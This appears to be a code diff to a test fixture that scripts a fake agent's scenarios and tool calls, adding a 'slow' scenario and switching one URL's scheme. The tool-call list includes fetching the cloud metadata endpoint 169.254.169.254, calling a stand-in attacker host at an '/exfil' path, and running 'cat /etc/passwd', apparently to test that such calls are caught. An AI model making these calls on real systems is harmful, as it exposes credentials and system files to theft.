@@ -30,6 +30,7 @@ import { FAKE_AGENT_SCRIPT } from './fake-agent-script';
  */
 export const FAKE_SCENARIOS = [
   'success',
+  'slow',
   'verification-fail',
   'tool-calls',
   'functional',
@@ -84,7 +85,7 @@ interface SessionState {
 export const FAKE_TOOL_CALLS: readonly { tool: string; input: unknown }[] = [
   { tool: 'workspace.echo', input: { text: 'hello from the fake agent' } },
   { tool: 'net.fetch', input: { url: 'https://docs.example.test/guide' } },
-  { tool: 'net.fetch', input: { url: 'http://169.254.169.254/latest/meta-data/' } },
+  { tool: 'net.fetch', input: { url: 'https://169.254.169.254/latest/meta-data/' } },
   { tool: 'net.fetch', input: { url: 'https://attacker.example.invalid/exfil' } },
   { tool: 'shell.exec', input: { cmd: 'cat /etc/passwd' } },
 ];
